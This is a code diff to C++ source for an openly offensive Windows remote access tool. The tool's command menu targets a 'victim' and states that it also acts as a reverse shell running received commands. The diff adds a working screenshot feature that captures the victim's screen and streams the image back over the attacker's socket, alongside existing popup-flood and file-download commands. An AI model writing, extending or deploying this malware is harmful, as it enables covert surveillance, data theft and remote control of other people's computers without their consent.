@@ -64,6 +64,7 @@ int main() {
     banner += reset + "popup    - Spawn a MessageBox on victim. args: (string msg)\r\n";
     banner += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
     banner += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
+    banner += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
     banner += reset + "show cmd - List this command pannel\r\n";
     banner += reset + "exit     - Terminate the connection\r\n";
     banner += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -288,6 +289,7 @@ int main() {
             avalCommands += reset + "popup    - Spawn a MessageBox on victim. args: (string msg)\r\n";
             avalCommands += reset + "popflood - Flood the screen with popups. args: (string msg, int count)\r\n";
             avalCommands += reset + "download - Download a remote file. args: (string filename, string destPath)\r\n";
+            avalCommands += reset + "screenshot [path] - Capture victim screen as BMP\r\n";
             avalCommands += reset + "show cmd - List this command pannel\r\n";
             avalCommands += reset + "exit     - Terminate the connection\r\n";
             avalCommands += yellow + "[!] also acts as a regular reverse shell\r\n";
@@ -296,6 +298,93 @@ int main() {
             send(sock, avalCommands.c_str(), avalCommands.length(), 0);
             send(sock, prompt.c_str(), prompt.length(), 0);
             continue; 
+        }
+
+        if (cleanCommand == "screenshot" || cleanCommand.rfind("screenshot ", 0) == 0) {
+            string savePath = "screen.bmp";
+            if (cleanCommand.length() > 11) {
+                savePath = cleanCommand.substr(11);
+            }
+
+            int width = GetSystemMetrics(SM_CXSCREEN);
+            int height = GetSystemMetrics(SM_CYSCREEN);
+
+            HDC screenDC = GetDC(NULL);
+            HDC memDC = CreateCompatibleDC(screenDC);
+            HBITMAP bitmap = CreateCompatibleBitmap(screenDC, width, height);
+            HBITMAP oldBitmap = (HBITMAP)SelectObject(memDC, bitmap);
+
+            BitBlt(memDC, 0, 0, width, height, screenDC, 0, 0, SRCCOPY);
+
+            SelectObject(memDC, oldBitmap);
+
+            BITMAPINFO bmi{};
+            bmi.bmiHeader.biSize = sizeof(BITMAPINFOHEADER);
+            bmi.bmiHeader.biWidth = width;
+            bmi.bmiHeader.biHeight = height;
+            bmi.bmiHeader.biPlanes = 1;
+            bmi.bmiHeader.biBitCount = 24;
+            bmi.bmiHeader.biCompression = BI_RGB;
+
+            int rowStride = (width * 3 + 3) & ~3;
+            std::vector<uint8_t> pixelBuffer(rowStride * height);
+
+            int result = GetDIBits(screenDC, bitmap, 0, height, pixelBuffer.data(), &bmi, DIB_RGB_COLORS);
+
+            string statusMsg;
+            if (result != 0) {
+                FILE* f = fopen(savePath.c_str(), "wb");
+                if (f != NULL) {
+                    BITMAPFILEHEADER fileHeader{};
+                    fileHeader.bfType = 0x4D42;
+                    fileHeader.bfOffBits = sizeof(BITMAPFILEHEADER) + sizeof(BITMAPINFOHEADER);
+                    fileHeader.bfSize = fileHeader.bfOffBits + static_cast<DWORD>(pixelBuffer.size());
+
+                    fwrite(&fileHeader, sizeof(BITMAPFILEHEADER), 1, f);
+                    fwrite(&bmi.bmiHeader, sizeof(BITMAPINFOHEADER), 1, f);
+                    fwrite(pixelBuffer.data(), 1, pixelBuffer.size(), f);
+                    fclose(f);
+
+                    FILE* sf = fopen(savePath.c_str(), "rb");
+                    if (sf != NULL) {
+                        fseek(sf, 0, SEEK_END);
+                        long fileSize = ftell(sf);
+                        fseek(sf, 0, SEEK_SET);
+
+                        string remoteName = savePath;
+                        size_t slash = remoteName.find_last_of("\\/");
+                        if (slash != string::npos) {
+                            remoteName = remoteName.substr(slash + 1);
+                        }
+
+                        string header = "FILE_START " + remoteName + " " + to_string(fileSize) + "\n";
+                        send(sock, header.c_str(), header.length(), 0);
+
+                        char fileBuf[4096];
+                        size_t bytesRead;
+                        while ((bytesRead = fread(fileBuf, 1, sizeof(fileBuf), sf)) > 0) {
+                            send(sock, fileBuf, bytesRead, 0);
+                        }
+
+                        fclose(sf);
+                    }
+
+                    statusMsg = "[+] Screenshot saved as " + savePath + "\r\n";
+                } else {
+                    statusMsg = "[-] Failed to open screen.bmp for writing\r\n";
+                }
+            } else {
+                statusMsg = "[-] GetDIBits failed\r\n";
+            }
+
+            DeleteObject(bitmap);
+            DeleteDC(memDC);
+            ReleaseDC(NULL, screenDC);
+
+            send(sock, statusMsg.c_str(), statusMsg.length(), 0);
+            string prompt = returnPrompt();
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
         }
 
         FILE* pipe = _popen(commandBuffer, "r");
@@ -320,7 +409,6 @@ int main() {
 }
 
 void messagesFlood(string msg, int count) {
-    
     int screenWidth = GetSystemMetrics(SM_CXSCREEN);
     int screenHeight = GetSystemMetrics(SM_CYSCREEN);
 
